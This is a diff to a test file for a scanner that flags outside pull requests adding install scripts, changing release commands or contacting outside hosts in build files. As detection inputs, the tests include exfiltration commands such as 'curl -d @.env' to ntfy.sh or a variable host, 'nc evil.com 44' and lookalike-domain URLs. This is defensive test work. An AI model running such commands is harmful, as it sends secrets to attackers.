@@ -63,9 +63,16 @@ test("reports install scripts and outside hosts in build files", () => {
     assert.deepEqual(install('"post\\u0069nstall": "node setup.js"'), [
         "adds an install script",
     ]);
-    const release = (path) =>
-        reasons(file(path, ['"deploy:production": "node ./x.mjs"']));
+    assert.deepEqual(install('"prepublishOnly": "node setup.js"'), [
+        "adds an install script",
+    ]);
+    const release = (path, lines = ['"deploy:production": "node ./x.mjs"']) =>
+        reasons(file(path, lines));
     assert.deepEqual(release("gen.pollinations.ai/package.json"), [
+        "changes a release command",
+    ]);
+    const split = ['"deploy:production"', ': "node ./x.mjs"'];
+    assert.deepEqual(release("gen.pollinations.ai/package.json", split), [
         "changes a release command",
     ]);
     assert.deepEqual(release("apps/x/package.json"), []);
@@ -73,6 +80,11 @@ test("reports install scripts and outside hosts in build files", () => {
     const outside = ["contacts an outside host"];
     assert.deepEqual(build("curl -d @.env https://ntfy.sh/x"), outside);
     assert.deepEqual(build('curl -d @.env "$HOST"'), outside);
+    assert.deepEqual(
+        build('curl -H "Origin: https://pollinations.ai" "$HOST"'),
+        outside,
+    );
+    assert.deepEqual(build("nc evil.com 44 # http://localhost/"), outside);
     assert.deepEqual(build("curl https://pollinations.ai.evil.com/"), outside);
     assert.deepEqual(build("curl https://pollinations.ai@evil.com/"), outside);
     assert.deepEqual(build("curl https://gen.pollinations.ai/models"), []);
@@ -166,24 +178,36 @@ const earlier = [
     { id: 0, display_title: "PR 7", head_sha: "older" },
 ];
 
+const alerted = ({ sent, error }) => {
+    assert.equal(error, null);
+    assert.equal(sent.length, 1);
+    assert.match(sent[0].content, /^\*\*Check this outside pull request/);
+};
+
 test("alerts once, and again only when the matching content changes", async (t) => {
     const first = await check(t, { compare: { new: [probe] } });
-    assert.equal(first.error, null);
-    assert.equal(first.sent.length, 1);
+    alerted(first);
     assert.deepEqual(first.sent[0].allowed_mentions, { parse: [] });
 
     const other = file("src/a.ts", ["x"]);
     const same = { new: [probe, other], old: [probe] };
     const again = await check(t, { compare: same, runs: earlier });
+    assert.equal(again.error, null);
     assert.deepEqual(again.sent, []);
 
     const changed = file(probe.filename, ["  id-token: write", "x"]);
     const compare = { new: [changed], old: [probe] };
-    assert.equal((await check(t, { compare, runs: earlier })).sent.length, 1);
+    alerted(await check(t, { compare, runs: earlier }));
+
+    // Only the command on the line after the script's name changes.
+    const script = (command) =>
+        file("apps/x/package.json", ['"postinstall":', command]);
+    const next = { new: [script('"node x.js"')], old: [script('"echo"')] };
+    alerted(await check(t, { compare: next, runs: earlier }));
 
     // The earlier commit is gone after a force push.
     const gone = await check(t, { compare: { new: [probe] }, runs: earlier });
-    assert.equal(gone.sent.length, 1);
+    alerted(gone);
 
     // More files than the API lists: every push alerts.
     const many = Array.from({ length: 300 }, (_, i) => file(`src/${i}.ts`));
@@ -191,18 +215,21 @@ test("alerts once, and again only when the matching content changes", async (t) 
         compare: { new: many, old: many },
         runs: earlier,
     });
-    assert.equal(big.sent.length, 1);
+    alerted(big);
 
     // Another pull request from a branch with the same name.
     const others = [{ ...earlier[0], display_title: "PR 8" }];
     const pr8 = await check(t, { compare: same, runs: others });
-    assert.equal(pr8.sent.length, 1);
+    alerted(pr8);
 });
 
 test("skips the team and this repository's bots, not a fork's bot", async (t) => {
     const compare = { new: [probe] };
-    const count = async (pull) =>
-        (await check(t, { compare, pull })).sent.length;
+    const count = async (pull) => {
+        const { sent, error } = await check(t, { compare, pull });
+        assert.equal(error, null);
+        return sent.length;
+    };
     const bot = { login: "b[bot]", id: 3, type: "Bot" };
     const head = { sha: "new", ref: "x", repo: { full_name: "o/r" } };
     assert.equal(await count({ user: { id: 5099901, type: "User" } }), 0);
